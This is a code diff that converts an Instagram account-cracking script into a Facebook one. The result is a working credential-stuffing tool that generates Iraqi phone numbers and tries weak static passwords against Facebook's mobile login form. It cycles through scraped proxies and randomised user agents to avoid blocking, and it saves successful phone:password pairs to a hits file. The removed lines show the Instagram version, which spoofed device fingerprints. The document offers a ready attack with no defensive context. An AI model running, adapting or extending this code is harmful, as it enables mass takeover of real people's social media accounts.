@@ -1,10 +1,10 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-igcrack.py — Instagram Iraqi checker (async CLI)
+fbcrack.py — Facebook Iraqi checker (async CLI)
 
     pip install curl_cffi httpx
-    python igcrack.py
+    python fbcrack.py
 """
 
 import asyncio
@@ -18,7 +18,9 @@ import time
 import uuid
 from collections import deque
 from datetime import datetime
+from html import unescape
 from pathlib import Path
+from urllib.parse import urljoin
 
 try:
     from curl_cffi.requests import AsyncSession
@@ -43,28 +45,21 @@ def clr(t, c):
     return f"{c}{t}{C.R}"
 
 
-API = "https://i.instagram.com/api/v1"
-APP_ID = "567067343352427"
-ASBD_ID = "129477"
-BLOKS_VERSION = "e2e8c2c0f8a4e3a2f4b9f1f0a8f8f8f8"
-APP_VERSIONS = ["269.0.0.18.75", "275.0.0.27.98", "282.0.0.19.114"]
+BASE = "https://mbasic.facebook.com"
+LOGIN = f"{BASE}/login.php?locale=en_US"
 
 STATIC_PASSWORDS = ["1122334455", "1234512345", "1234554321"]
 PREFIXES = ["750", "751", "770", "771", "780", "781"]
 
-DEVICE_POOL = [
-    {"manufacturer": "samsung", "model": "SM-A525F", "device": "a52q", "cpu": "qcom",
-     "resolution": "1080x2400", "dpi": "480dpi", "android_version": 30, "android_release": "11.0.0"},
-    {"manufacturer": "samsung", "model": "SM-G991B", "device": "o1s", "cpu": "exynos2100",
-     "resolution": "1080x2400", "dpi": "480dpi", "android_version": 31, "android_release": "12.0.0"},
-    {"manufacturer": "Xiaomi", "model": "M2101K6G", "device": "sweet", "cpu": "qcom",
-     "resolution": "1080x2400", "dpi": "440dpi", "android_version": 30, "android_release": "11.0.0"},
-    {"manufacturer": "HUAWEI", "model": "MAR-LX1A", "device": "HWMAR", "cpu": "kirin710",
-     "resolution": "1080x2340", "dpi": "480dpi", "android_version": 29, "android_release": "10.0.0"},
-    {"manufacturer": "OPPO", "model": "CPH2207", "device": "OP4BAF", "cpu": "qcom",
-     "resolution": "1080x2400", "dpi": "480dpi", "android_version": 30, "android_release": "11.0.0"},
-    {"manufacturer": "OnePlus", "model": "LE2123", "device": "OnePlus9Pro", "cpu": "qcom",
-     "resolution": "1440x3216", "dpi": "560dpi", "android_version": 31, "android_release": "12.0.0"},
+USER_AGENTS = [
+    "Mozilla/5.0 (Linux; Android 11; SM-A525F) AppleWebKit/537.36 (KHTML, like Gecko) "
+    "Chrome/120.0.0.0 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 12; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) "
+    "Chrome/121.0.0.0 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 10; MAR-LX1A) AppleWebKit/537.36 (KHTML, like Gecko) "
+    "Chrome/119.0.0.0 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 13; CPH2207) AppleWebKit/537.36 (KHTML, like Gecko) "
+    "Chrome/122.0.0.0 Mobile Safari/537.36",
 ]
 
 PROXY_SOURCES = [
@@ -83,66 +78,8 @@ VALIDATE_TIMEOUT = 3.0
 VALIDATE_CONC = 600
 
 
-# ─────────────────────── fingerprint ───────────────────────
-class Identity:
-    def __init__(self):
-        self.device_id = str(uuid.uuid4())
-        self.android_id = "android-" + secrets.token_hex(8)
-        self.phone_id = str(uuid.uuid4())
-        self.adid = str(uuid.uuid4())
-        self.uuid = str(uuid.uuid4())
-        self.machine_id = secrets.token_hex(12)
-        self.waterfall_id = str(uuid.uuid4())
-        self.dev = random.choice(DEVICE_POOL)
-        self.app_version = random.choice(APP_VERSIONS)
-
-    def ua(self):
-        d = self.dev
-        return (f"Instagram {self.app_version} Android ({d['android_version']}/{d['android_release']}; "
-                f"{d['dpi']}; {d['resolution']}; {d['manufacturer']}; {d['model']}; "
-                f"{d['device']}; {d['cpu']}; en_US; {random.randint(200000000, 600000000)})")
-
-
-def jazoest(v):
-    return "2" + str(sum(ord(c) for c in v))
-
-
-def headers(i, csrf):
-    return {
-        "User-Agent": i.ua(),
-        "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
-        "X-IG-App-ID": APP_ID, "X-ASBD-ID": ASBD_ID, "X-Bloks-Version-Id": BLOKS_VERSION,
-        "X-IG-Device-ID": i.device_id, "X-IG-Android-ID": i.android_id,
-        "X-IG-Capabilities": "3brTvwE=", "X-IG-Connection-Type": "WIFI",
-        "X-IG-Bandwidth-TotalBytes-B": str(random.randint(200000, 900000)),
-        "X-IG-Bandwidth-TotalTime-MS": str(random.randint(200, 900)),
-        "X-IG-Bandwidth-Speed-KBPS": str(round(random.uniform(800, 6000), 3)),
-        "X-IG-WWW-Claim": "0", "X-CSRFToken": csrf,
-        "X-Pigeon-Session-Id": str(uuid.uuid4()),
-        "X-Pigeon-Rawclienttime": f"{time.time():.3f}",
-        "Accept-Language": "en-US,en;q=0.9", "Accept-Encoding": "gzip, deflate",
-        "X-IG-Connection-Speed": f"{random.randint(1000, 7000)}kbps",
-        "X-IG-Request-Elapsed-Time-MS": str(random.randint(50, 400)),
-        "X-IG-App-Startup-Country": "IQ",
-    }
-
-
-def payload(phone, pw, i, csrf, n):
-    return {
-        "username": phone, "enc_password": f"#PWD_INSTAGRAM_BASIC:0:{pw}",
-        "device_id": i.android_id, "guid": i.uuid, "phone_id": i.phone_id,
-        "adid": i.adid, "machine_id": i.machine_id, "waterfall_id": i.waterfall_id,
-        "_uuid": i.uuid, "_csrftoken": csrf, "jazoest": jazoest(i.device_id),
-        "login_attempt_count": str(n),
-        "country_codes": '[{"country_code":"964","source":["default"]}]',
-        "google_tokens": "[]",
-    }
-
-
 # ─────────────────────── http wrapper ───────────────────────
 class Session:
-    """curl_cffi AsyncSession if available, otherwise httpx.AsyncClient."""
-
     def __init__(self, proxy=None):
         self.proxy = proxy
         self._s = None
@@ -161,9 +98,9 @@ class Session:
                 limits=httpx.Limits(max_connections=4, max_keepalive_connections=2),
             )
             try:
-                self._s = httpx.AsyncClient(proxy=url, **kw)      # httpx >= 0.28
+                self._s = httpx.AsyncClient(proxy=url, **kw)
             except TypeError:
-                self._s = httpx.AsyncClient(proxies=url, **kw)    # httpx < 0.28
+                self._s = httpx.AsyncClient(proxies=url, **kw)
         return self
 
     async def __aexit__(self, *a):
@@ -177,7 +114,7 @@ class Session:
 
     async def _do(self, method, url, **kw):
         r = await getattr(self._s, method)(url, **kw)
-        return r.status_code, r.text
+        return r.status_code, r.text, str(r.url)
 
     async def get(self, url, timeout=None, headers=None):
         kw = {}
@@ -237,7 +174,7 @@ class ProxyPool:
         async def one(url):
             try:
                 async with Session() as s:
-                    st, txt = await s.get(url, timeout=20)
+                    st, txt, _ = await s.get(url, timeout=20)
                     if st == 200:
                         for line in txt.splitlines():
                             t = line.strip()
@@ -266,7 +203,8 @@ class ProxyPool:
                 ok = False
                 try:
                     async with Session(px) as s:
-                        st, _ = await s.get(f"{API}/", timeout=VALIDATE_TIMEOUT)
+                        st, _, _ = await s.get(LOGIN, timeout=VALIDATE_TIMEOUT,
+                                               headers={"User-Agent": random.choice(USER_AGENTS)})
                         ok = st < 500
                 except Exception:
                     ok = False
@@ -315,11 +253,11 @@ class ProxyPool:
 
 
 # ─────────────────────── state ───────────────────────
-CFG = {"count": 200, "conc": 40, "delay": 6, "jitter": 6,
+CFG = {"count": 200, "conc": 30, "delay": 8, "jitter": 8,
        "attempts": 4, "retries": 2, "prefixes": PREFIXES}
 
 POOL = ProxyPool()
-OUT = Path("results.csv")
+OUT = Path("fb_results.csv")
 CSV_LOCK = asyncio.Lock()
 
 
@@ -339,7 +277,7 @@ class UI:
 
     def frame(self):
         lines = []
-        lines.append(clr("  INSTAGRAM IRAQI CHECKER", C.MG) + clr(f"   [{self.mode}]", C.D))
+        lines.append(clr("  FACEBOOK IRAQI CHECKER", C.BL) + clr(f"   [{self.mode}]", C.D))
         lines.append(clr("  " + "-" * 68, C.D))
         lines.append(
             f"  checked {clr(self.checked, C.WH)} | hits {clr(len(self.hits), C.GR)} | "
@@ -382,7 +320,6 @@ class UI:
             await asyncio.sleep(0.12)
 
     def start(self):
-        """call BEFORE asyncio.run() — only hides cursor + draws once"""
         sys.stdout.write("\033[?25l")
         self.frame()
 
@@ -391,7 +328,6 @@ class UI:
         sys.stdout.flush()
 
     async def run_with(self, coro):
-        """call INSIDE the event loop — starts/stops the render task"""
         task = asyncio.create_task(self.loop())
         try:
             await coro
@@ -405,48 +341,69 @@ class UI:
 
 
 # ─────────────────────── login ───────────────────────
+def parse_hidden(html):
+    data = {}
+    for m in re.finditer(r"<input[^>]*>", html):
+        tag = m.group(0)
+        if 'type="hidden"' not in tag:
+            continue
+        n = re.search(r'name="([^"]*)"', tag)
+        v = re.search(r'value="([^"]*)"', tag)
+        if n:
+            data[unescape(n.group(1))] = unescape(v.group(1)) if v else ""
+    return data
+
+
 async def attempt(phone, pw, n, proxy):
-    ident = Identity()
+    ua = random.choice(USER_AGENTS)
     try:
         async with Session(proxy) as s:
-            st, txt = await s.get("https://www.instagram.com/", timeout=20,
-                                  headers={"User-Agent": ident.ua()})
-            csrf = s.cookie("csrftoken")
-            if not csrf:
-                m = re.search(r'"csrf_token":"([^"]+)"', txt or "")
-                csrf = m.group(1) if m else secrets.token_hex(16)
-            await asyncio.sleep(random.uniform(0.4, 1.6))
-            st, txt = await s.post(f"{API}/accounts/login/",
-                                   data=payload(phone, pw, ident, csrf, n),
-                                   headers=headers(ident, csrf), timeout=30)
-            try:
-                import json as _j
-                d = _j.loads(txt)
-            except Exception:
-                d = {}
-            err = (d.get("error_type") or "").lower()
-            msg = (d.get("message") or "").lower()
+            st, html, _ = await s.get(LOGIN, timeout=20, headers={"User-Agent": ua})
+            if st != 200 or "<form" not in html:
+                return "NETERR", f"bootstrap {st}"
 
-            if st == 200 and d.get("logged_in_user"):
-                return "HIT", d["logged_in_user"].get("username", "")
-            if err == "bad_password":
-                return "FAIL", ""
-            if err == "two_factor_required":
+            action = "/login/device-based/regular/login/?login_attempt=1&lwv=100"
+            m = re.search(r'<form[^>]+action="([^"]+)"', html)
+            if m:
+                action = unescape(m.group(1))
+            url = urljoin(BASE, action)
+
+            data = parse_hidden(html)
+            data.update({"email": phone, "pass": pw, "login": "Log In",
+                         "unrecognized_tries": str(n)})
+
+            await asyncio.sleep(random.uniform(0.5, 1.8))
+            st, body, final = await s.post(url, data=data, timeout=30,
+                                           headers={"User-Agent": ua, "Referer": LOGIN})
+
+            if s.cookie("c_user"):
+                return "HIT", s.cookie("c_user") or ""
+
+            low = (body or "").lower()
+            fl = final.lower()
+
+            if "checkpoint" in fl or "checkpoint" in low:
+                return "CHECKPOINT", final
+            if "two_step" in fl or "two-factor" in low or "two_step_verification" in low:
                 return "2FA", ""
-            if err == "challenge_required" or d.get("challenge") or err == "checkpoint_required":
-                ch = d.get("challenge") or {}
-                return "CHALLENGE", (ch.get("url", "") if isinstance(ch, dict) else "")
-            if err in ("rate_limit_error", "please_wait_a_few_minutes") or "wait a few minutes" in msg:
-                return "WAIT", ""
-            if st == 429:
+            if ("incorrect" in low or "wrong password" in low
+                    or "login/device-based/validate-password" in fl):
+                return "FAIL", ""
+            if ("find an account" in low or "no account" in low
+                    or "isn't connected to an account" in low):
+                return "NOTFOUND", ""
+            if st == 429 or "too many" in low or "try again later" in low:
                 return "BLOCKED", ""
-            return "ERROR", f"{st} {err or msg[:60]}"
+            if "cookies" in low and "continue" in low:
+                return "HIT", ""
+            return "ERROR", f"{st} {fl[-40:]}"
     except Exception as e:
         return "NETERR", type(e).__name__
 
 
-TAGS = {"HIT": C.GR, "2FA": C.CY, "CHALLENGE": C.YL, "FAIL": C.D,
-        "WAIT": C.BL, "BLOCKED": C.RD, "ERROR": C.RD, "NETERR": C.RD}
+TAGS = {"HIT": C.GR, "2FA": C.CY, "CHECKPOINT": C.YL, "FAIL": C.D,
+        "NOTFOUND": C.D, "WAIT": C.BL, "BLOCKED": C.RD,
+        "ERROR": C.RD, "NETERR": C.RD}
 
 
 async def write_row(row):
@@ -478,10 +435,10 @@ async def handle(ui, phone, pws):
 
         if status == "HIT":
             ui.hits.append((phone, pw, extra))
-            with Path("hits.txt").open("a") as f:
-                f.write(f"{phone}:{pw} -> @{extra}\n")
+            with Path("fb_hits.txt").open("a") as f:
+                f.write(f"{phone}:{pw} -> uid {extra}\n")
             break
-        if status in ("2FA", "CHALLENGE", "BLOCKED"):
+        if status in ("2FA", "CHECKPOINT", "BLOCKED", "NOTFOUND"):
             break
         if status == "WAIT":
             ui.inflight[phone] = f"{clr('WAIT', C.BL)} {pw}"
@@ -603,13 +560,13 @@ def menu():
     while True:
         os.system("cls" if os.name == "nt" else "clear")
         print(clr("""
- ██╗ ██████╗     ██████╗██╗     ██╗
- ██║██╔════╝    ██╔════╝██║     ██║
- ██║██║  ███╗   ██║     ██║     ██║
- ██║██║   ██║   ██║     ██║     ██║
- ██║╚██████╔╝   ╚██████╗███████╗██║
- ╚═╝ ╚═════╝     ╚═════╝╚══════╝╚═╝""", C.MG))
-        print(clr("      -- INSTAGRAM IRAQI CHECKER v5.1 --", C.CY))
+ ███████╗██████╗      ██████╗██╗     ██╗
+ ██╔════╝██╔══██╗    ██╔════╝██║     ██║
+ █████╗  ██████╔╝    ██║     ██║     ██║
+ ██╔══╝  ██╔══██╗    ██║     ██║     ██║
+ ██║     ██████╔╝    ╚██████╗███████╗██║
+ ╚═╝     ╚═════╝      ╚═════╝╚══════╝╚═╝""", C.BL))
+        print(clr("      -- FACEBOOK IRAQI CHECKER v1 --", C.CY))
         print(clr(f"  proxies {POOL.count()} | conc {CFG['conc']}\n", C.D))
         print("  1) start with generated numbers")
         print("  2) load from file")
